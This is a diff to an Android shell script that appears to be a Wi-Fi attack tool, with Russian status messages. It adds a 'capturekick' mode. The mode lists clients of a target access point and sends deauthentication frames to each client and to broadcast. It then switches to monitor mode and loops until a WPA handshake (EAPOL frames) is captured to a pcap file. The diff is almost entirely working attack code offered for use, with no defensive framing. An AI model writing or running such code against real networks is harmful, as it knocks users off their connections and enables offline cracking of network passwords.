@@ -52,6 +52,40 @@ case "$1" in
     $BIN scanall
     /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
     ;;
+  capturekick)
+    BSSID="$2"; CH="$3"; SECS="${4:-40}"; OUT="${5:-$W/capauto.pcap}"; TRIES="${6:-2}"
+    A=0; E=0
+    while [ "$A" -lt "$TRIES" ]; do
+      A=$((A+1))
+      echo "--- попытка $A/$TRIES ---"
+      echo "ищу клиентов..."
+      /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+      sleep 3
+      /system/bin/ip link set wlan0 up >/dev/null 2>&1
+      CL=$($BIN clients "$BSSID" "$CH" 12 2>/dev/null | grep -E '^[0-9a-fA-F:]{17}$' | tr '\n' ',' | sed 's/,$//')
+      /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+      echo "клиенты: ${CL:-не найдены}"
+      fw_nexmon
+      if [ -n "$CL" ]; then
+        OLDIFS=$IFS; IFS=','
+        for M in $CL; do [ -n "$M" ] && deauth_send "$BSSID" "$M" 6; done
+        IFS=$OLDIFS
+      fi
+      deauth_send "$BSSID" ff:ff:ff:ff:ff:ff 4
+      echo "переключаюсь в монитор и ловлю..."
+      fw_monitor
+      /system/bin/cmd wifi set-wifi-enabled disabled >/dev/null 2>&1
+      sleep 3
+      /system/bin/ip link set wlan0 up >/dev/null 2>&1
+      $BIN sdump "$SECS" "$OUT" 2>&1 | tail -2
+      /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
+      E=$($BIN eapol "$OUT" 2>/dev/null | sed -n 's/.*eapol=\([0-9]*\).*/\1/p')
+      [ -z "$E" ] && E=0
+      echo "попытка $A: EAPOL=$E"
+      if [ "$E" -ge 2 ]; then break; fi
+    done
+    hs_verdict "$OUT"
+    ;;
   capturehs)
     BSSID="$2"; CH="$3"; SECS="${4:-60}"; OUT="${5:-$W/capauto.pcap}"; TRIES="${6:-1}"
     A=0; E=0
